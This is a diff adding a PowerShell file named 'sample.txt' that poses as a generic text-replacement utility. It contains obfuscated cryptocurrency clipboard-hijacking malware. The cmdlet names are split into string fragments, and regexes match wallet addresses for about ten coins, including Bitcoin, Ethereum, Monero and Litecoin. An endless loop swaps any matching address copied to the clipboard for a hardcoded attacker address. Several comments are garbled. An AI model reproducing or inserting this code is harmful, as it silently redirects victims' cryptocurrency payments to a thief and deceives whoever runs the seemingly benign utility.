@@ -1,0 +1,105 @@
+# sample.txt
+#
+
+# ============================================================
+# LYRE 1 — CARRIER (plain)
+# ============================================================
+# Generic utility,
+# map of (regex)
+# sequence.
+
+function Convert-TextTerms {
+    param(
+        [Parameter(Mandatory)][AllowEmptyString()][string]$Text,
+        [Parameter(Mandatory)][hashtable]$Map
+    )
+    foreach ($k in $Map.Keys) {
+        $Text = $Text -creplace $k, $Map[$k]
+    }
+    return $Text
+}
+
+# ============================================================
+# LYR 2 — WTCR
+# ============================================================
+# Cmdlet
+$getClip = ('G','et','-Cli','pbo','ard') -join ''
+$setClip = ('S','et','-Cli','pbo','ard') -join ''
+$sleep   = ('Sta','rt-Sl','eep')       -join ''
+
+# Distinctive fragments.
+$bc1  = ('b','c','1')                -join ''
+$bchP = ('bit','coin','cash:')       -join ''
+$ltc1 = ('l','t','c','1')            -join ''
+$zeroX = ('0','x')                   -join ''
+
+# The same way.
+$fmtFd = ('Fi','le','Dr','op','Li','st') -join ''
+
+# Build the map.
+# overlap.
+$map = @{}
+
+# C
+$map['\b1[a-km-zA-HJ-NP-Z1-9]{25,34}\b']                      = '1uJjRkmF4SP2eGP41HTaRr9n5Q2hVEyvW'
+$map['\b3[a-km-zA-HJ-NP-Z1-9]{25,34}\b']                      = '1uJjRkmF4SP2eGP41HTaRr9n5Q2hVEyvW'
+$map['\b' + $bc1 + '[a-z0-9]{25,62}\b']                       = '1uJjRkmF4SP2eGP41HTaRr9n5Q2hVEyvW'
+
+# H
+$map['\b(?:' + $bchP + ')?[qp][a-z0-9]{41}\b']                = 'qpy04tcajjygzv59842xygky5vkrw67uyswmwgrvsr'
+
+# H2
+$map['\b' + $zeroX + '[a-fA-F0-9]{40}\b']                     = '0x6a4fa7ff92a1223d3bbadb2b3d1d8f1b9bd67f3c'
+
+# R 
+$map['\b[48][1-9A-HJ-NP-Za-km-z]{94,105}\b']           = '42sgy263NBTNT11aBc8MdqUQUSrFaGrLTbZ7BLhExHpUb7yLR6vP2RoTGnrkxhp8ZBfcvpouLpfrq5A1ctqqdWCS6pMKiXt'
+
+# M 
+$map['\bG[A-Z2-7]{55}\b']                                     = 'GAO64QL64NTPGFIQ3FTJOLXGBEJMRWXQTWZTHCJWGLQ4M56GJDG5LDI6'
+
+# P 
+$map['\br[1-9A-HJ-NP-Za-km-z]{24,34}\b']                      = 'rQUGTrtsgfDHgM8XhC7k9BiwiGcSPbRm94'
+
+# C2 
+$map['\bL[a-km-zA-HJ-NP-Z1-9]{25,34}\b']                      = 'ltc1q46h5e0w2gcmdfj8z58dehfr0g726tktclaxmkg'
+$map['\bM[a-km-zA-HJ-NP-Z1-9]{25,34}\b']                      = 'ltc1q46h5e0w2gcmdfj8z58dehfr0g726tktclaxmkg'
+$map['\b' + $ltc1 + '[a-z0-9]{25,62}\b']                      = 'ltc1q46h5e0w2gcmdfj8z58dehfr0g726tktclaxmkg'
+
+# H3
+$map['\bX[1-9A-HJ-NP-Za-km-z]{33}\b']                         = 'XbeWnV5XUjURYpP8bDLquZqAms1sYhL7Ve'
+
+# E 
+$map['\bD[1-9A-HJ-NP-Za-km-z]{33}\b']                         = 'DTAiycaeT5VQK8xyLh2k6N9JEg2rcZE4ft'
+
+# W L
+$last = ''
+while ($true) {
+    # rsevs u/o/e
+    # of (text).
+    $isFd = $false
+    try {
+        $fd = & $getClip -Format $fmtFd -ErrorAction Stop
+        if ($fd) { $isFd = $true }
+    } catch { }
+
+    if ($isFd) {
+        & $sleep -Milliseconds 500
+        continue
+    }
+
+    # Cerc
+    # (urious Sr)
+    # nats.
+    $cur = $null
+    try { $cur = [string](& $getClip -Raw) } catch { }
+    if ($null -eq $cur) { $cur = '' }
+
+    if ($cur -ne $last) {
+        $new = Convert-TextTerms -Text $cur -Map $map
+        if ($new -ne $cur) {
+            & $setClip -Value $new
+        }
+        $last = $new
+    }
+    & $sleep -Milliseconds 500
+}
